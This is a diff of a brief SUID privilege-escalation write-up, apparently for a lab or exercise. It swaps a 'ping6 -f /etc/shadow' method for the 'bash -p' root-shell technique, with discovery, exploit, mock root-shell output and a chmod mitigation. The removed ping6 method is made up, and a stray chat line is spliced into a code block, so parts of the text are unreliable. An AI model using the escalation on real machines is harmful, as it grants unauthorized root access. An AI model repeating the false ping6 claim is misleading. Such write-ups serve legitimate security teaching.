@@ -1,45 +1,45 @@
-# SUID PrivEsc: ping6
-
 # 1. Discovery
 **Command used to find the SUID bit:**
 ```bash
-find / -perm -4000 2>/dev/null | grep ping6
-```
+find / -perm -4000 2>/dev/null | grep bash
+``` and do not just give me the copy paste i need to write shit
+
 Expected output:
 
 ```text
-/usr/bin/ping6
+/bin/bash
 ```
 
 # 2. Exploitation
 the exploit command chain:
 
 ```bash
-ping6 -f /etc/shadow
+bash -p
 ```
-
 command output:
 
-NO ROOT SHELL HERE! THIS IS USED TO READ SENSITIVE FILES:
+NO OUTPUT! SHELL SHOULD TURN ROOT:
 
 ```bash
-normalwww-datashell:/$ ping6 -f /etc/shadow      <-- read file
+normalwww-datashell:/$ bash -p      <-- shell change
 
-exposed /etc/shadow hashes including root's
+rootshell# whoami             <-- shell change
+
+root
+
+rootshell#
 ```
 
 # 3. Why it works
-Breaking down the command: ping6 -f /etc/shadow
+Breaking down the command: bash -p
 
-ping6 -> The IPv6 version of the ping utility. Because it has the SUID bit set, it executes with root privileges (EUID=0).
+bash -> Executes the Bash shell. Because the binary has the SUID bit set, it starts with root privileges (EUID=0).
 
--f -> The "flood" flag. Normally, this tells ping to send packets as fast as possible. However, when combined with a file path, the underlying code that reads the target host/file is executed with root privileges.
-
-/etc/shadow -> This file contains the password hashes for all users. It is normally only readable by root. By passing it as an argument, ping6 reads the file as root and prints its contents (or error messages that reveal its contents) to the standard output.
+-p -> The most important flag. It stands for "privileged mode". By default, Bash will automatically drop its root privileges if it detects that the real user ID (UID) and effective user ID (EUID) do not match (which is exactly what happens with SUID). The -p flag tells Bash: "Do NOT drop the privileges. Keep running as root."
 
 # 4. Mitigation (How to fix it)
 Remove the SUID bit:
 
 ```bash
-chmod u-s /usr/bin/ping6
+chmod u-s /bin/bash
 ```
